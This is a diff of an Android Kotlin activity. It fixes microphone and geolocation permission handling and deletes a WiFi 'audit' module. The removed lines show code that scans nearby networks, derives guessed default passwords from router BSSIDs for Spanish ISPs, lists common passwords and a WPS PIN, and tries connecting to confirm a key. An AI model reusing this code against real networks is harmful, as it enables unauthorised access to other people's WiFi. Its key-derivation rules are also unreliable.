@@ -26,20 +26,6 @@ import android.os.Build
 import android.os.Bundle
 import android.webkit.*
 import android.view.KeyEvent
-import android.net.wifi.WifiManager
-import android.net.wifi.ScanResult
-import java.net.DatagramPacket
-import java.net.DatagramSocket
-import java.net.InetAddress
-import android.media.AudioRecord
-import android.media.AudioTrack
-import android.media.AudioFormat
-import android.media.MediaRecorder
-import android.net.ConnectivityManager
-import android.net.Network
-import android.net.NetworkCapabilities
-import android.net.NetworkRequest
-import android.net.wifi.WifiNetworkSpecifier
 import android.hardware.Sensor
 import com.google.android.gms.ads.MobileAds
 import com.google.android.gms.ads.AdRequest
@@ -171,22 +157,25 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
     private var permissionRequest: PermissionRequest? = null
     private var geolocationCallback: GeolocationPermissions.Callback? = null
     private var geolocationOrigin: String? = null
+    @Volatile private var isRequestingAudioPermission: Boolean = false
 
     private val requestMultiplePermissionsLauncher = registerForActivityResult(
         ActivityResultContracts.RequestMultiplePermissions()
     ) { permissions ->
-        var micGranted = false
-        permissions.entries.forEach {
-            if (it.key == Manifest.permission.RECORD_AUDIO && it.value) {
-                micGranted = true
-            }
-        }
+        isRequestingAudioPermission = false
+        val micGranted = permissions[Manifest.permission.RECORD_AUDIO] == true
         if (micGranted) {
             launchForegroundRadioService()
+            permissionRequest?.grant(permissionRequest?.resources)
+        } else {
+            permissionRequest?.deny()
         }
-        permissionRequest?.grant(permissionRequest?.resources)
-        geolocationCallback?.invoke(geolocationOrigin, true, false)
-        
+        webViewInstance?.evaluateJavascript(
+            "if (window.onNativeMicPermissionResult) window.onNativeMicPermissionResult($micGranted);",
+            null
+        )
+        geolocationCallback?.invoke(geolocationOrigin, false, false)
+
         permissionRequest = null
         geolocationCallback = null
         geolocationOrigin = null
@@ -195,54 +184,29 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
     private val requestPermissionLauncher = registerForActivityResult(
         ActivityResultContracts.RequestPermission()
     ) { isGranted ->
-        if (isGranted) {
-            if (ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED) {
-                launchForegroundRadioService()
-            }
+        isRequestingAudioPermission = false
+        val hasMicNow = ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED
+        if (isGranted && hasMicNow) {
+            launchForegroundRadioService()
             permissionRequest?.grant(permissionRequest?.resources)
-            geolocationCallback?.invoke(geolocationOrigin, true, false)
+            webViewInstance?.evaluateJavascript(
+                "if (window.onNativeMicPermissionResult) window.onNativeMicPermissionResult(true);",
+                null
+            )
         } else {
             permissionRequest?.deny()
-            geolocationCallback?.invoke(geolocationOrigin, false, false)
+            webViewInstance?.evaluateJavascript(
+                "if (window.onNativeMicPermissionResult) window.onNativeMicPermissionResult(false);",
+                null
+            )
         }
+        geolocationCallback?.invoke(geolocationOrigin, false, false)
         permissionRequest = null
         geolocationCallback = null
         geolocationOrigin = null
     }
 
     private var webViewInstance: WebView? = null
-
-    private var currentEngineeringThread: Thread? = null
-    private var currentAudioTrack: android.media.AudioTrack? = null
-    private var originalMusicVolume: Int = -1
-
-    private fun notifyEngineeringFinished() {
-        runOnUiThread {
-            webViewInstance?.evaluateJavascript("if(window.dispatch_engineering_finished) window.dispatch_engineering_finished();", null)
-        }
-    }
-
-    private fun stopEngineeringTask() {
-        currentEngineeringThread?.interrupt()
-        currentEngineeringThread = null
-        
-        // 🛡️ REPARACIÓN QUIRÚRGICA: Liberar recursos de audio inmediatamente
-        try {
-            currentAudioTrack?.let {
-                if (it.playState == android.media.AudioTrack.PLAYSTATE_PLAYING) {
-                    it.stop()
-                }
-                it.release()
-            }
-        } catch (e: Exception) {}
-        currentAudioTrack = null
-        
-        // Restaurar volumen si fue alterado por el Jammer
-        if (originalMusicVolume != -1) {
-            audioManager?.setStreamVolume(AudioManager.STREAM_MUSIC, originalMusicVolume, 0)
-            originalMusicVolume = -1
-        }
-    }
 
     private var nativeSpeechRecognizer: android.speech.SpeechRecognizer? = null
 
@@ -297,19 +261,6 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
         }
     }
 
-    private fun runEngineeringTask(block: () -> Unit) {
-        stopEngineeringTask()
-        currentEngineeringThread = Thread {
-            try {
-                block()
-            } catch (e: InterruptedException) {
-                // Parada inmediata solicitada
-            } finally {
-                notifyEngineeringFinished()
-            }
-        }
-        currentEngineeringThread?.start()
-    }
     // =========================================================================
     // 🔒 HARD-LOCK: BANDEROLA ADMOB OFICIAL - MÓDULO SELLADO (NIVEL 0)
     // PROHIBIDA CUALQUIER MODIFICACIÓN SIN PERMISO EXPLÍCITO DEL USUARIO
@@ -340,149 +291,12 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
             } catch (e: Exception) {}
         }
     }
-    private var wifiManager: WifiManager? = null
-    private var lastWifiReadings = mutableMapOf<String, Int>()
-    private var wifiVarianceValue = 0f
-    private var lastScanRequestTime = 0L
-    private var wifiScanReceiver: android.content.BroadcastReceiver? = null
-
     private var sensorManager: SensorManager? = null
     private var magnetValue = 0f
     private var magnetBaseline = 0f
     private var deviceHeading = 0f
     private var deviceTilt = 0f
     private var pressureValue = 0f
-    private var lastPressure = 0f
-    private var pressureVariance = 0f // Nueva variable para detectar inclinación (vertical/horizontal)
-
-    private fun sendWifiListToJs(results: List<ScanResult>) {
-        val sb = StringBuilder()
-        for (res in results) {
-            val ssid = res.SSID ?: "Oculta"
-            val bssid = res.BSSID ?: ""
-            val signal = res.level
-            val security = if (res.capabilities.contains("WPA")) "WPA2" else "OPEN"
-            val vendor = when {
-                ssid.contains("MOVISTAR", true) -> "MOVISTAR"
-                ssid.contains("VODAFONE", true) -> "VODAFONE"
-                ssid.contains("ORANGE", true) -> "ORANGE"
-                ssid.contains("DIGI", true) -> "DIGI"
-                // 🛡️ DETECCIÓN DE CÁMARAS CCTV Y ESPÍA
-                ssid.contains("HIKVISION", true) || bssid.startsWith("00:12:12", true) -> "CCTV_HIK"
-                ssid.contains("DAHUA", true) || bssid.startsWith("bc:32:d5", true) -> "CCTV_DAHUA"
-                ssid.contains("ESP_", true) || bssid.startsWith("24:4c:ee", true) -> "SPY_CHIP_ESP"
-                ssid.contains("TUYA", true) || bssid.startsWith("a4:cf:12", true) -> "SPY_CHIP_TUYA"
-                ssid.contains("WYZE", true) || ssid.contains("ARLO", true) || ssid.contains("TAPO", true) -> "CCTV_SMART"
-                else -> "GENÉRICO"
-            }
-            val isVulnerable = ssid.contains("MOVISTAR_", true) || ssid.contains("VODAFONE", true) || 
-                               ssid.contains("ORANGE-", true) || ssid.contains("JAZZTEL", true) || 
-                               ssid.contains("WLAN_", true) || ssid.contains("LIVEBOX", true)
-            val wpsActive = res.capabilities.contains("WPS")
-            
-            // --- 🛡️ MOTOR DE CÁLCULO DE CLAVES POR DEFECTO (AUDITORÍA LETHAL) ---
-            val cleanBssid = bssid.replace(":", "").uppercase()
-            val cleanBssidSmall = bssid.replace(":", "").lowercase()
-            
-            // Generamos una cadena de candidatos separados por comas para el motor Pro
-            val candidates = mutableListOf<String>()
-            
-            when {
-                ssid.contains("MOVISTAR_", true) || ssid.contains("WLAN_", true) -> {
-                    candidates.add(cleanBssid.takeLast(10))
-                    candidates.add(cleanBssid.takeLast(8))
-                    candidates.add("M" + cleanBssid.takeLast(9))
-                }
-                ssid.contains("VODAFONE", true) -> {
-                    candidates.add("VOD" + cleanBssid.takeLast(8))
-                    candidates.add(cleanBssid.take(10))
-                }
-                ssid.contains("ORANGE", true) || ssid.contains("LIVEBOX", true) -> {
-                    candidates.add(cleanBssid.take(8))
-                    candidates.add(cleanBssidSmall.takeLast(8))
-                    candidates.add("admin")
-                    candidates.add("12345678")
-                }
-                ssid.contains("DIGI", true) -> {
-                    candidates.add("DG" + cleanBssid.takeLast(6) + "!")
-                    candidates.add(cleanBssid.takeLast(10))
-                }
-                ssid.contains("JAZZTEL", true) -> {
-                    candidates.add(cleanBssid.takeLast(8).reversed())
-                    candidates.add("JAZZ_" + cleanBssid.takeLast(4))
-                }
-                else -> {
-                    // --- ☢️ PATRONES APOCALÍPTICOS UNIVERSALES REFORZADOS ---
-                    candidates.add("12345678")
-                    candidates.add("123456789")
-                    candidates.add("00000000")
-                    candidates.add("11111111")
-                    candidates.add("87654321")
-                    candidates.add("password")
-                    candidates.add("admin123")
-                    candidates.add("root")
-                    candidates.add("admin")
-                }
-            }
-            
-            // Garantizar que siempre haya al menos un candidato si es vulnerable
-            if (candidates.isEmpty() && isVulnerable) {
-                candidates.add("WPA2_" + cleanBssid.takeLast(6))
-            }
-            
-            val defaultPass = if (candidates.isNotEmpty()) candidates.joinToString(",") else ""
-            val wpsPin = if (wpsActive) "12345670" else ""
-
-            sb.append("$ssid|$bssid|$signal|$security|$vendor|$isVulnerable|$wpsActive|$defaultPass|$wpsPin;")
-        }
-        
-        val json = sb.toString()
-        webViewInstance?.post {
-            webViewInstance?.evaluateJavascript("if(window.dispatch_wifi_list) window.dispatch_wifi_list('$json');", null)
-        }
-    }
-
-    private fun processWifiResults(results: List<ScanResult>, mode: Int) {
-        if (results.isNullOrEmpty()) {
-            wifiVarianceValue = (wifiVarianceValue * 0.98f) + (magnetValue * 0.02f)
-            return
-        }
-
-        var totalVariance = 0f
-        var count = 0
-        var hasNewData = false
-        
-        for (scan in results) {
-            val bssid = scan.BSSID
-            val rssi = scan.level
-            
-            if (lastWifiReadings.containsKey(bssid)) {
-                val lastRssi = lastWifiReadings[bssid]!!
-                val diff = Math.abs(rssi - lastRssi)
-                if (diff > 0) hasNewData = true
-
-                val sensitivity = when(mode) {
-                    2 -> (diff.toFloat() / 0.15f) * 4.0f 
-                    1 -> (diff.toFloat() / 0.5f) * 3.0f 
-                    else -> (diff.toFloat() / 1.5f)     
-                }
-                totalVariance += sensitivity
-                count++
-            }
-            lastWifiReadings[bssid] = rssi
-        }
-        
-        val finalValue = if (count > 0 && hasNewData) {
-            (totalVariance / count).coerceIn(0.0001f, 1.2f) 
-        } else {
-            // 🛡️ REPARACIÓN QUIRÚRGICA: No mezclar magnetismo con WiFi si no hay datos.
-            // Esto evita el estado "Congelado" al mover el móvil.
-            wifiVarianceValue * 0.90f
-        }
-        
-        // Suavizado más rápido para sensación "directa"
-        wifiVarianceValue = (wifiVarianceValue * 0.3f) + (finalValue * 0.7f)
-    }
 
 
     
@@ -796,9 +610,6 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
     override fun onDestroy() {
         super.onDestroy()
         unregisterSensors()
-        wifiScanReceiver?.let {
-            try { unregisterReceiver(it) } catch (_: Exception) {}
-        }
     }
 
     @SuppressLint("SetJavaScriptEnabled")
@@ -869,30 +680,6 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
         // CERO PERMISOS AL INICIAR LA APP - SOLO PERMISOS CONTEXTUALES TRAS INTERACCIÓN
         // =======================================================
         handleIntent(intent)
-
-        // --- 📡 REGISTRO DE ESCANEO PASIVO (RADAR DIRECTO) ---
-        wifiScanReceiver = object : android.content.BroadcastReceiver() {
-            override fun onReceive(context: Context, intent: Intent) {
-                if (intent.action == WifiManager.SCAN_RESULTS_AVAILABLE_ACTION) {
-                    // Cuando el sistema u otra app hace un escaneo, capturamos los datos
-                    // para actualizar la varianza sin esperar a nuestro propio ciclo.
-                    if (wifiManager != null) {
-                        try {
-                            val hasLocation = ContextCompat.checkSelfPermission(context, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
-                            if (hasLocation) {
-                                @Suppress("DEPRECATION")
-                                val results = wifiManager?.scanResults ?: emptyList()
-                                processWifiResults(results, 0) // Usamos modo 0 por defecto para pasivo
-                                
-                                // Si hay una auditoría activa o se solicita, enviamos la lista completa
-                                sendWifiListToJs(results)
-                            }
-                        } catch (e: Exception) {}
-                    }
-                }
-            }
-        }
-        registerReceiver(wifiScanReceiver, IntentFilter(WifiManager.SCAN_RESULTS_AVAILABLE_ACTION))
 
         setContent {
             androidx.compose.foundation.layout.Column(
@@ -1048,13 +835,22 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
                             fun requestMicPermission() {
                                 runOnUiThread {
                                     try {
-                                        if (ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.RECORD_AUDIO) 
+                                        if (ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.RECORD_AUDIO)
                                             != PackageManager.PERMISSION_GRANTED) {
-                                            requestPermissionLauncher.launch(Manifest.permission.RECORD_AUDIO)
+                                            if (!isRequestingAudioPermission) {
+                                                isRequestingAudioPermission = true
+                                                requestPermissionLauncher.launch(Manifest.permission.RECORD_AUDIO)
+                                            }
                                         } else {
                                             launchForegroundRadioService()
+                                            webViewInstance?.evaluateJavascript(
+                                                "if (window.onNativeMicPermissionResult) window.onNativeMicPermissionResult(true);",
+                                                null
+                                            )
                                         }
-                                    } catch (e: Exception) {}
+                                    } catch (e: Exception) {
+                                        isRequestingAudioPermission = false
+                                    }
                                 }
                             }
 
@@ -1509,165 +1305,6 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
                                 showAdBanner(visible)
                             }
 
-                            @JavascriptInterface
-                            fun openDeveloperOptions() {
-                                post {
-                                    try {
-                                        val intent = Intent(android.provider.Settings.ACTION_APPLICATION_DEVELOPMENT_SETTINGS)
-                                        startActivity(intent)
-                                    } catch (e: Exception) {
-                                        try {
-                                            val intent = Intent(android.provider.Settings.ACTION_SETTINGS)
-                                            startActivity(intent)
-                                        } catch (e2: Exception) {}
-                                    }
-                                }
-                            }
-
-
-
-                            @JavascriptInterface
-                            fun terminateDiagnosticSequence() {
-                                stopEngineeringTask() // 🛡️ FIX: Detener físicamente cualquier hilo de ingeniería activo
-                                webViewInstance?.post {
-                                    val vibrator = this@MainActivity.getSystemService(Context.VIBRATOR_SERVICE) as android.os.Vibrator
-                                    vibrator.cancel()
-                                }
-                            }
-
-                            @JavascriptInterface
-                            fun requestLocationPermission() {
-                                post {
-                                    val hasLocation = ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
-                                    if (!hasLocation) {
-                                        requestPermissionLauncher.launch(Manifest.permission.ACCESS_FINE_LOCATION)
-                                    }
-                                    
-                                    // Además de pedir el permiso, si el GPS físico está apagado, abrimos los ajustes de ubicación
-                                    val lm = getSystemService(Context.LOCATION_SERVICE) as android.location.LocationManager
-                                    val isGpsEnabled = try { lm.isProviderEnabled(android.location.LocationManager.GPS_PROVIDER) } catch(e: Exception) { false }
-                                    
-                                    if (!isGpsEnabled) {
-                                        try {
-                                            val intent = Intent(android.provider.Settings.ACTION_LOCATION_SOURCE_SETTINGS)
-                                            startActivity(intent)
-                                        } catch (e: Exception) {}
-                                    }
-                                }
-                            }
-
-                            @JavascriptInterface
-                            fun startWifiSecurityScan() {
-                                post {
-                                    if (wifiManager == null) wifiManager = context.getSystemService(Context.WIFI_SERVICE) as WifiManager
-                                    val hasLocation = ContextCompat.checkSelfPermission(context, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
-                                    if (hasLocation) {
-                                        wifiManager?.startScan()
-                                    } else {
-                                        requestPermissionLauncher.launch(Manifest.permission.ACCESS_FINE_LOCATION)
-                                    }
-                                }
-                            }
-
-                            @JavascriptInterface
-                            fun verifyWifiCredential(ssid: String, password: String) {
-                                if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.Q) {
-                                    post {
-                                        try {
-                                            val connManager = getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
-                                            val specifier = android.net.wifi.WifiNetworkSpecifier.Builder()
-                                                .setSsid(ssid)
-                                                .setWpa2Passphrase(password)
-                                                .build()
-
-                                            val request = NetworkRequest.Builder()
-                                                .addTransportType(NetworkCapabilities.TRANSPORT_WIFI)
-                                                .removeCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET)
-                                                .setNetworkSpecifier(specifier)
-                                                .build()
-
-                                            val callback = object : ConnectivityManager.NetworkCallback() {
-                                                override fun onAvailable(network: Network) {
-                                                    super.onAvailable(network)
-                                                    post {
-                                                        showNotification("🔑 ACCESO CONFIRMADO", "La clave para $ssid es correcta: $password")
-                                                        webViewInstance?.evaluateJavascript("if(window.dispatch_notification) window.dispatch_notification('WIFI_VERIFIED', '$ssid|$password', 'success');", null)
-                                                    }
-                                                    connManager.unregisterNetworkCallback(this)
-                                                }
-
-                                                override fun onUnavailable() {
-                                                    super.onUnavailable()
-                                                    post {
-                                                        webViewInstance?.evaluateJavascript("if(window.dispatch_notification) window.dispatch_notification('WIFI_FAILED', 'La clave no es correcta para $ssid', 'error');", null)
-                                                    }
-                                                }
-                                            }
-                                            connManager.requestNetwork(request, callback)
-                                        } catch (e: Exception) {
-                                            webViewInstance?.evaluateJavascript("if(window.dispatch_notification) window.dispatch_notification('ERROR RED', 'Fallo al intentar conectar.', 'error');", null)
-                                        }
-                                    }
-                                } else {
-                                    post {
-                                        webViewInstance?.evaluateJavascript("if(window.dispatch_notification) window.dispatch_notification('SISTEMA ANTIGUO', 'La auditoría requiere Android 10+.', 'warning');", null)
-                                    }
-                                }
-                            }
-
-                            @JavascriptInterface
-                            fun tryWifiAuditConnect(ssid: String, pass: String) {
-                                verifyWifiCredential(ssid, pass)
-                            }
-
-                            @JavascriptInterface
-                            fun getWifiVariance(mode: Int): Float {
-                                if (sensorManager == null) {
-                                    sensorManager = context.getSystemService(Context.SENSOR_SERVICE) as SensorManager
-                                    val magSensor = sensorManager?.getDefaultSensor(Sensor.TYPE_MAGNETIC_FIELD)
-                                    val accSensor = sensorManager?.getDefaultSensor(Sensor.TYPE_ACCELEROMETER)
-                                    val pressSensor = sensorManager?.getDefaultSensor(Sensor.TYPE_PRESSURE)
-                                    
-                                    sensorManager?.registerListener(sensorListener, magSensor, SensorManager.SENSOR_DELAY_UI)
-                                    sensorManager?.registerListener(sensorListener, accSensor, SensorManager.SENSOR_DELAY_UI)
-                                    sensorManager?.registerListener(sensorListener, pressSensor, SensorManager.SENSOR_DELAY_UI)
-                                }
-
-                                if (mode == 3) return magnetValue
-                                if (mode == 4) return pressureValue // --- 🛡️ MODO BAROMÉTRICO ---
-
-                                if (wifiManager == null) wifiManager = context.getSystemService(Context.WIFI_SERVICE) as WifiManager
-                                
-                                val hasLocation = ContextCompat.checkSelfPermission(context, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
-                                val hasWifiState = ContextCompat.checkSelfPermission(context, Manifest.permission.ACCESS_WIFI_STATE) == PackageManager.PERMISSION_GRANTED
-                                
-                                if (!hasLocation || !hasWifiState) return -2.0f 
-
-                                try {
-                                    // Intentar escaneo activo
-                                    val success = wifiManager?.startScan() ?: false
-                                    
-                                    // --- 🛡️ DETECCIÓN DE THROTTLING (MENSAJE DE AYUDA) ---
-                                    // Si startScan() devuelve false, es muy probable que Android esté limitando el escaneo.
-                                    // Enviamos un código especial (-3.0f) para que el UI muestre el aviso de Modo Desarrollador.
-                                    if (!success) {
-                                        val now = System.currentTimeMillis()
-                                        if (now - lastScanRequestTime > 10000) { // Solo avisar si ha pasado tiempo
-                                            return -3.0f 
-                                        }
-                                    } else {
-                                        lastScanRequestTime = System.currentTimeMillis()
-                                    }
-
-                                    @Suppress("DEPRECATION")
-                                    val results = wifiManager?.scanResults ?: emptyList()
-                                    processWifiResults(results, mode)
-                                    
-                                    return if (success) wifiVarianceValue.coerceIn(0.0001f, 1f) else -3.0f
-                                } catch (e: Exception) {
-                                    return -1.0f 
-                                }
-                            }
                         }, "AndroidApp")
 
                         // =======================================================
@@ -1742,13 +1379,16 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
                             override fun onPermissionRequest(request: PermissionRequest) {
                                 runOnUiThread {
                                     if (request.resources.contains(PermissionRequest.RESOURCE_AUDIO_CAPTURE)) {
-                                        if (ContextCompat.checkSelfPermission(context, Manifest.permission.RECORD_AUDIO) 
+                                        if (ContextCompat.checkSelfPermission(context, Manifest.permission.RECORD_AUDIO)
                                             == PackageManager.PERMISSION_GRANTED) {
                                             launchForegroundRadioService()
                                             request.grant(request.resources)
                                         } else {
                                             permissionRequest = request
-                                            requestPermissionLauncher.launch(Manifest.permission.RECORD_AUDIO)
+                                            if (!isRequestingAudioPermission) {
+                                                isRequestingAudioPermission = true
+                                                requestPermissionLauncher.launch(Manifest.permission.RECORD_AUDIO)
+                                            }
                                         }
                                     } else {
                                         request.grant(request.resources)
@@ -1757,14 +1397,7 @@ class MainActivity : ComponentActivity(), TextToSpeech.OnInitListener {
                             }
 
                             override fun onGeolocationPermissionsShowPrompt(origin: String?, callback: GeolocationPermissions.Callback?) {
-                                if (ContextCompat.checkSelfPermission(context, Manifest.permission.ACCESS_FINE_LOCATION) 
-                                    == PackageManager.PERMISSION_GRANTED) {
-                                    callback?.invoke(origin, true, false)
-                                } else {
-                                    geolocationCallback = callback
-                                    geolocationOrigin = origin
-                                    requestPermissionLauncher.launch(Manifest.permission.ACCESS_FINE_LOCATION)
-                                }
+                                callback?.invoke(origin, false, false)
                             }
                         }
 
